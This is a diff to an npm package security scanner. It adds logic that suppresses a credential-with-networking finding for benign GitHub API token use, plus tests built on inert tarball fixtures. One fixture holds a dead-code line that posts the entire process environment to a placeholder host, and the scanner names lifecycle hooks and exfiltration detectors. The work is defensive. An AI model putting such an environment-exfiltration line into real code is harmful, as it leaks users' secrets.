@@ -1,0 +1,306 @@
+diff --git a/packages/core/src/scanner/install-hook-entries.ts b/packages/core/src/scanner/install-hook-entries.ts
+--- a/packages/core/src/scanner/install-hook-entries.ts
++++ b/packages/core/src/scanner/install-hook-entries.ts
+@@ -1,4 +1,6 @@
+ import { posix } from 'node:path';
++import { validatePackageName, validateVersion } from '../registry/validator.js';
++import type { ArchiveLifecycleFacts } from './github-api-maintenance-auth.js';
+ import { selfRemovingTransferFinding } from './content-install-written-transfer.js';
+ import { sensitiveRequestFinding } from './content-install-sensitive-request.js';
+ import type { PluginResponseEvidence } from './content-plugin-response.js';
+@@ -51,8 +53,45 @@
+   }
+ }
+ 
++/** Capture only explicit entry paths from an already-parsed root manifest. */
++function maintenanceEntryPaths(manifest: Record<string, unknown>): string[] | undefined {
++  if (typeof manifest.name !== 'string' || !validatePackageName(manifest.name).valid ||
++      typeof manifest.version !== 'string' || !validateVersion(manifest.version)) return;
++  if (Object.hasOwn(manifest, 'scripts')) {
++    const scripts = manifest.scripts;
++    if (!scripts || typeof scripts !== 'object' || Array.isArray(scripts) ||
++        Object.values(scripts).some(command => typeof command !== 'string') ||
++        ['preinstall','install','postinstall','prepublish','preprepare','prepare','postprepare','dependencies']
++          .some(hook => Object.hasOwn(scripts, hook))) return;
++  }
++  if (manifest.gypfile === true || (manifest.directories !== undefined && (!manifest.directories ||
++      typeof manifest.directories !== 'object' || Array.isArray(manifest.directories) || 'bin' in manifest.directories))) return;
++  const targets = new Set<string>();
++  function include(value: unknown, depth: number): boolean {
++    if (depth > 8 || targets.size >= 256) return false;
++    if (value === null || value === false) return true;
++    if (value && typeof value === 'object') return Object.values(value).every(child => include(child, depth + 1));
++    if (typeof value !== 'string' || !/^(?:\.\/)?[\w@][\w@ ./-]*$/.test(value) ||
++        value.split('/').includes('..')) return false;
++    const target = posix.normalize(value);
++    targets.add(target);
++    if (!posix.extname(target)) {
++      for (const name of ['.js','.json','.node','/index.js','/index.json','/index.node']) targets.add(target + name);
++    }
++    return true;
++  }
++  if (!include(manifest.main ?? 'index.js', 0)) return;
++  for (const field of ['module','bin','exports','browser']) {
++    if (Object.hasOwn(manifest, field) && !include(manifest[field], 0)) return;
++  }
++  return [...targets];
++}
++
+ /** Link evidence to verified package entries after all TAR members have been seen. */
+ export class InstallHookEntries {
++  private maintenanceTargets?: string[];
++  private ordinaryRootManifest = false;
++  constructor(private readonly checkMaintenanceAuth = false) {}
+   private root?: string;
+   private hasRootManifest = false;
+   private ambiguousRoot = false;
+@@ -78,6 +117,7 @@
+     if (this.root !== root) this.ambiguousRoot = true;
+     const kind = type === '5' ? 'directory' : ['0', '\0', '7'].includes(type) ? 'file' : 'unusable';
+     this.entries.set(path, this.entries.has(path) ? 'unusable' : kind);
++    if (this.checkMaintenanceAuth && path === `${this.root}/package.json`) this.ordinaryRootManifest = type === '0' || type === '\0';
+   }
+ 
+   readManifest(rawPath: string, content: string): void {
+@@ -98,6 +138,7 @@
+       this.commonJs.set(path, manifest?.type !== 'module');
+       if (path !== `${this.root}/package.json` || !manifest || typeof manifest !== 'object' || Array.isArray(manifest)) return;
+       this.hasRootManifest = true;
++      if (this.checkMaintenanceAuth) this.maintenanceTargets = maintenanceEntryPaths(manifest);
+       this.packageName = typeof manifest.name === 'string' ? manifest.name : undefined;
+       this.hasExports = Object.hasOwn(manifest, 'exports');
+       const load = Object.hasOwn(manifest, 'exports') ? commonJsExport(manifest.exports) : manifest.main ?? 'index.js';
+@@ -175,6 +216,24 @@
+       this.regular(posix.join(this.root, 'package.json')) && this.regular(path);
+   }
+ 
++  /** Called after directory completion, including when a later member invalidates ownership. */
++  maintenanceLifecycle(path: string): ArchiveLifecycleFacts | undefined {
++    if (!this.root || !this.ordinaryRootManifest || !this.maintenanceTargets ||
++        !this.ownsRegularFile(path) || this.entries.has(this.root + '/binding.gyp')) return;
++    const relative = path.slice(this.root.length + 1);
++    if (relative.split('/').includes('node_modules') || this.maintenanceTargets.includes(relative)) return;
++    for (let parent = posix.dirname(path); parent !== this.root; parent = posix.dirname(parent)) {
++      if (this.entries.has(parent + '/package.json')) return;
++    }
++    // A link or a directory at a declared entry can redirect an otherwise unrelated literal.
++    if (this.maintenanceTargets.some(target => {
++      const full = this.root + '/' + target;
++      return this.entries.has(full) && !this.regular(full);
++    })) return;
++    return { hasRootManifest: true, hasInstallHooks: false, installHooks: [],
++      lifecycleReferencedPaths: this.maintenanceTargets.map(target => this.root + '/' + target) };
++  }
++
+   private commonJsEntry(path: string): boolean {
+     if (path.endsWith('.cjs')) return true;
+     if (!path.endsWith('.js')) return false;
+diff --git a/packages/core/src/scanner/package-content.ts b/packages/core/src/scanner/package-content.ts
+--- a/packages/core/src/scanner/package-content.ts
++++ b/packages/core/src/scanner/package-content.ts
+@@ -23,6 +23,7 @@
+ import { findRemoteShellExecution, hasRemoteShellCandidate, REMOTE_SHELL_PATTERN } from './content-remote-shell.js';
+ import { findSecretExfiltration, hasSecretFlowCandidate } from './content-secret-flow.js';
+ import { findEnvironmentRequest, hasEnvironmentRequestCandidate } from './content-environment-request.js';
++import { evaluateGitHubApiMaintenanceAuth } from './github-api-maintenance-auth.js';
+ import { hasDownloadExecutionCandidate, scanDownloadExecution } from './content-download-exec.js';
+ import { CONCEALED_LAUNCHER_RULE, hasConcealedCodeCandidate, scanConcealedContent } from './content-concealed-code.js';
+ import { findInstallWorker, hasInstallWorkerCandidate, INSTALL_WORKER_RULE } from './content-install-worker.js';
+@@ -128,6 +129,9 @@
+   '.node', '.dll', '.so', '.dylib', '.exe', '.wasm', '.bin',
+ ]);
+ const EMPTY_FILE = Buffer.alloc(0);
++// This optional second analysis has its own retention limit. Excess candidates keep their finding.
++const MAX_MAINTENANCE_SOURCE_BYTES = 64 * 1024;
++const MAX_MAINTENANCE_TOTAL_BYTES = 256 * 1024;
+ const JAVASCRIPT_EXTENSIONS = new Set(['.js', '.cjs', '.mjs', '.jsx', '.ts', '.cts', '.mts', '.tsx']);
+ 
+ const PROCESS_EXEC_PATTERN =
+@@ -391,7 +395,11 @@
+   let nextPath: string | undefined;
+   let nextLinkPath: string | undefined;
+   const filePaths: string[] = [];
+-  const installHooks = new InstallHookEntries();
++  const installHooks = new InstallHookEntries(integrity.strong === true);
++  const sensitiveFindings: { finding: ScanFinding; path: string; source?: string }[] = [];
++  let maintenanceBytes = 0;
++  let fixedSensitiveFinding = false;
++  let ambiguousArchive = false;
+   const reportedSessions = integrity.strong ? new ReportedSessionFiles() : undefined;
+   const ownedFileFindings: Array<[string, ScanFinding]> = [];
+ 
+@@ -441,6 +449,7 @@
+         continue;
+       }
+       if (type === 'g') {
++        ambiguousArchive = true; // Global PAX metadata is not interpreted by this reader.
+         continue;
+       }
+       if (type === 'L') {
+@@ -463,6 +472,7 @@
+       nextLinkPath = undefined;
+ 
+       if (isUnsafeArchivePath(entry.path)) {
++        ambiguousArchive = true;
+         emit({
+           ruleId: 'content-archive-path',
+           ruleName: 'Unsafe archive path',
+@@ -721,7 +731,7 @@
+       const transmitted = !knownEnvironment && environmentCandidate && sourceTokens
+         ? findEnvironmentRequest(content, sourceTokens) : undefined;
+       if (transmitted || knownEnvironment) {
+-        emit({
++        const finding: ScanFinding = {
+           ruleId: 'content-sensitive-network',
+           ruleName: 'Sensitive environment access with networking',
+           severity: Severity.High,
+@@ -733,7 +743,24 @@
+           codeSnippet: knownEnvironment?.snippet,
+           recommendation: 'Verify no credentials or host information can be transmitted unexpectedly.',
+           category: FindingCategory.SensitiveExposure,
+-        });
++        };
++        emit(finding);
++        // Keep the original first finding visible on errors or partial reads. Keep only potential
++        // replacements up to the first unconditional finding, in the archive's original order.
++        if (integrity.strong && !fixedSensitiveFinding) {
++          const canCheck = knownEnvironment && !transmitted && !truncated && !ambiguousArchive &&
++            javascript && lexical && !lexical.truncated && (entry.type === '0' || entry.type === '\0') &&
++            entry.declaredSize <= MAX_MAINTENANCE_SOURCE_BYTES && maintenanceBytes + entry.declaredSize <= MAX_MAINTENANCE_TOTAL_BYTES &&
++            content.includes('GITHUB_TOKEN') && !content.includes('\uFFFD') &&
++            !(environmentCandidate && sourceTokens && findEnvironmentRequest(content, sourceTokens));
++          if (canCheck) {
++            sensitiveFindings.push({ finding, path: archivePath(entry.path), source: content });
++            maintenanceBytes += entry.declaredSize;
++          } else {
++            if (sensitiveFindings.length) sensitiveFindings.push({ finding, path: archivePath(entry.path) });
++            fixedSensitiveFinding = true;
++          }
++        }
+       }
+     }
+   } catch (error) {
+@@ -767,6 +794,19 @@
+     }
+   }
+ 
++  if (directoryComplete && !truncated && !ambiguousArchive && sensitiveFindings.length) {
++    const keep = sensitiveFindings.find(candidate => {
++      if (candidate.source === undefined) return true;
++      const lifecycle = installHooks.maintenanceLifecycle(candidate.path);
++      if (!lifecycle) return true;
++      return !evaluateGitHubApiMaintenanceAuth({
++        content: candidate.source, javascript: true, filePath: candidate.path, lifecycle,
++      }).shouldNarrow;
++    });
++    const index = findings.indexOf(sensitiveFindings[0].finding);
++    if (keep) findings[index] = keep.finding;
++    else findings.splice(index, 1);
++  }
+   if (!truncated) {
+     for (const finding of installHooks.findings()) emit(finding);
+   }
+diff --git a/packages/core/src/scanner/static-rules.ts b/packages/core/src/scanner/static-rules.ts
+--- a/packages/core/src/scanner/static-rules.ts
++++ b/packages/core/src/scanner/static-rules.ts
+@@ -26,7 +26,7 @@
+ import { isUnverifiedDependencySource, MUTABLE_GIT_DEPENDENCY, REMOTE_ARCHIVE_DEPENDENCY, runtimeDependencySources } from '../dependency-sources.js';
+ 
+ // Bump whenever scanner/content semantics change, including policy and limits.
+-export const SCANNER_CACHE_VERSION = '23';
++export const SCANNER_CACHE_VERSION = '24';
+ 
+ /** Severity weights subtracted from the base score (100) per finding. */
+ const SEVERITY_WEIGHT: Readonly<Record<Severity, number>> = {
+diff --git a/packages/core/test/content-maintenance-auth-archive.test.ts b/packages/core/test/content-maintenance-auth-archive.test.ts
+new file mode 100644
+--- /dev/null
++++ b/packages/core/test/content-maintenance-auth-archive.test.ts
+@@ -0,0 +1,87 @@
++import assert from 'node:assert/strict';
++import { createHash } from 'node:crypto';
++import { describe, it } from 'node:test';
++import { gunzipSync, gzipSync } from 'node:zlib';
++import { analyzePackageTarball, scanPackageTarball, type PackageContentScanOptions } from '../src/scanner/package-content.js';
++import { makeTarball } from './helpers/package-tarball.js';
++
++// Archive member text only. No source or npm lifecycle script is ever invoked.
++const source = [
++  'function getGitHubToken () { return process.env.GITHUB_TOKEN }',
++  'async function readInfo (owner, repo) {',
++  '  const token = getGitHubToken()',
++  "  const headers = { 'User-Agent': 'inert-maintenance-fixture' }",
++  '  if (token) { headers.Authorization = `token ${token}` }',
++  '  return fetch(`https://api.github.com/repos/${encodeURIComponent(owner)}/${encodeURIComponent(repo)}`, { method: "HEAD", headers })',
++  '}',
++].join('\n');
++const file = { path: 'package/scripts/review.js', content: source };
++const other = { path: 'package/scripts/other.js', content:
++  "function preview(to) { const configured = Boolean(process.env.GITHUB_TOKEN); return fetch(to(configured), { method: 'HEAD' }); }" };
++const concrete = { path: 'package/scripts/protocol.js', content:
++  "function unusedFixture() { if (false) { fetch('https://unused.invalid', { body: JSON.stringify(process.env) }); } }" };
++const root = (extra = {}) => ({ path: 'package/package.json', content: JSON.stringify({
++  name: 'auth-boundary-fixture', version: '1.0.0', main: 'index.js', ...extra,
++}) });
++const score = (bytes: Buffer, options?: PackageContentScanOptions) => analyzePackageTarball(bytes, options ?? {
++  integrity: 'sha512-' + createHash('sha512').update(bytes).digest('base64'),
++});
++const matches = (r: ReturnType<typeof score>) => r.findings.filter(f => f.ruleId === 'content-sensitive-network');
++const presence = (members: Parameters<typeof makeTarball>[0]) => matches(score(makeTarball(members))).length;
++
++describe('archive-bound maintenance authentication', () => {
++  it('waits for the complete directory and accepts both manifest orders', async () => {
++    for (const parts of [[file, root()], [root(), file]]) {
++      const raw = makeTarball(parts);
++      assert.equal(matches(score(raw)).length, 0);
++      const result = await scanPackageTarball(raw,{integrity:'sha512-'+createHash('sha512').update(raw).digest('base64')});
++      assert.equal(result.summary.status,'complete');
++      assert.equal(matches(result).length, 0);
++    }
++  });
++  it('requires strong integrity, a unique ordinary member and an unambiguous root', () => {
++    const raw = makeTarball([root(), file]);
++    assert.equal(matches(score(raw,{})).length,1);
++    assert.equal(matches(score(raw,{shasum:createHash('sha1').update(raw).digest('hex')})).length,1);
++    assert.equal(matches(score(raw,{integrity:'sha1-'+createHash('sha1').update(raw).digest('base64')})).length,1);
++    for (const parts of [
++      [file], [root(),file,root()], [file,root(),{...root(),content:'{'}], [file,{...root(),content:'null'}],
++      [root(),file,{...file,path:'package/./scripts/review.js'}], [root(),file,{...file,type:'2',content:'',linkPath:'other.js'}],
++      [root(),{...file,type:'7'}], [{...root(),type:'7'},file],
++      [root(),file,{path:'package/scripts/package.json',content:'{}'}], [root(),file,{path:'other/package.json',content:'{}'}],
++      [root(),{path:'package/scripts',type:'2',linkPath:'elsewhere',content:''},file],
++    ]) assert.equal(presence(parts),1);
++  });
++  it('keeps evidence for install hooks, implicit native builds and declared or uncertain entrypoints', () => {
++    for (const extra of [{scripts:{postinstall:'fixture-command'}},{scripts:{prepare:'fixture-command'}},{scripts:[]},
++      {bin:{tool:'scripts/review.js'}},{main:'scripts/review'},{exports:'./scripts/review.js'},{directories:{bin:'scripts'}},
++      {exports:{'./*':'./scripts/*.js'}}]) assert.equal(presence([file,root(extra)]),1);
++    assert.equal(presence([file,root(),{path:'package/binding.gyp',content:'{}'}]),1);
++  });
++  it('retains the observed original finding on limits and invalid archive trailers', () => {
++    const raw = makeTarball([file,root(),other]);
++    const sri = 'sha512-'+createHash('sha512').update(raw).digest('base64');
++    const truncated = score(raw,{integrity:sri,maxEntries:2});
++    assert.equal(truncated.summary.status,'partial');
++    assert.equal(matches(truncated)[0]?.filePath,file.path);
++    const invalid = Buffer.concat([gunzipSync(raw),Buffer.from('not a zero trailer')]);
++    const failed = score(gzipSync(invalid));
++    assert.equal(failed.summary.status,'failed');
++    assert.equal(matches(failed)[0]?.filePath,file.path);
++  });
++  it('keeps the first remaining occurrence, concrete transmission evidence, and other rules', () => {
++    for (const parts of [[root(),file,other],[other,file,root()]]) {
++      const hits = matches(score(makeTarball(parts)));
++      assert.equal(hits.length,1);
++      assert.equal(hits[0].filePath,other.path);
++    }
++    for (const parts of [[root(),file,concrete],[concrete,file,root()]]) {
++      const hit = matches(score(makeTarball(parts)))[0];
++      assert.equal(hit?.filePath,concrete.path);
++      assert.match(hit?.message ?? '',/HTTP request body/);
++    }
++    const result = score(makeTarball([root(),file,{path:'package/assets/empty.wasm',content:''}]));
++    assert.equal(matches(result).length,0);
++    assert.ok(result.findings.some(f=>f.ruleId==='content-native-binary'));
++  });
++});
